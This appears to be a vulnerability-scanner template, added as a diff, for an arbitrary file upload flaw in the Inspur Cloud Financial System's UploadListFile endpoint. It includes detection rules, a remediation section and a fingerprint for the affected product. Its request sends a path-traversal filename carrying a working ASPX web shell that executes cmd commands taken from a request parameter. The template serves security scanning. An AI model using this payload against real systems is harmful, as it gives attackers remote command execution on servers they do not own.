@@ -1,0 +1,105 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0265
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /cwbase/EP/ListContent/UploadListFile.ashx?uptype=attslib&keyid=1&key1=1&key2=1
+    Headers: 'Content-Type: multipart/form-data; boundary=---------------------------rww5upkbw6ctf0tu5hye'
+    PostData: |-
+      -----------------------------rww5upkbw6ctf0tu5hye
+      Content-Disposition: form-data; name="file"; filename="../../../../../../rce.aspx"
+      Content-Type: image/png
+
+      <%@ Page Language="Jscript" validateRequest="false" %>
+      <%
+      var c=new System.Diagnostics.ProcessStartInfo("cmd");
+      var e=new System.Diagnostics.Process();
+      var out:System.IO.StreamReader,EI:System.IO.StreamReader;
+      c.UseShellExecute=false;
+      c.RedirectStandardOutput=true;
+      c.RedirectStandardError=true;
+      e.StartInfo=c;
+      c.Arguments="/c " + Request.Item["cmd"];
+      e.Start();
+      out=e.StandardOutput;
+      EI=e.StandardError;
+      e.Close();
+      Response.Write(out.ReadToEnd() + EI.ReadToEnd());
+      System.IO.File.Delete(Request.PhysicalPath);
+      Response.End();%>
+      -----------------------------rww5upkbw6ctf0tu5hye--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: ../../../../../../rce.aspx
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - rce
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 浪潮云财务系统UploadListFile存在任意文件上传漏洞
+    Description: |-
+      浪潮云财务系统UploadListFile存在任意文件上传漏洞，允许攻击者上传恶意文件到服务器，可能导致远程代码执行、网站篡改或其他形式的攻击，严重威胁系统和数据安全。
+      上传请求里带的文件名是 `../../../../../../rce.aspx`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：body="/cwbase/web/scripts/jquery.js" || icon_hash="-1341069524"
+  en:
+    Name: Inspur Cloud Financial System UploadListFile Arbitrary File Upload Vulnerability
+    Description: |-
+      The UploadListFile of the Inspur cloud financial system has an arbitrary file upload vulnerability, allowing attackers to upload malicious files to the server, which may lead to remote code execution, website tampering, or other forms of attack, seriously threatening system and data security.
+      The upload request carries the file name `../../../../../../rce.aspx`, **and** the response returns a success status with the response body echoing that file name → the server is judged to have accepted this upload (most upload endpoints return a file path/URL containing the file name when they succeed).
+      This template only proves that "the file was accepted", which **does not mean it is executable** — proving getshell requires additionally accessing the uploaded path (a second step), and the corpus does not provide that path, so it was not generated; if the target echoes the request body verbatim (form echo page), a false positive may occur, please review manually.
+    Solution: Upload endpoints must require authentication and perform dual validation of suffix whitelist plus Content-Type; rename uploaded files (do not keep user-supplied file names) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` does not forward to PHP).
+    AffectedProducts: 'Fingerprint: body="/cwbase/web/scripts/jquery.js" || icon_hash="-1341069524"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
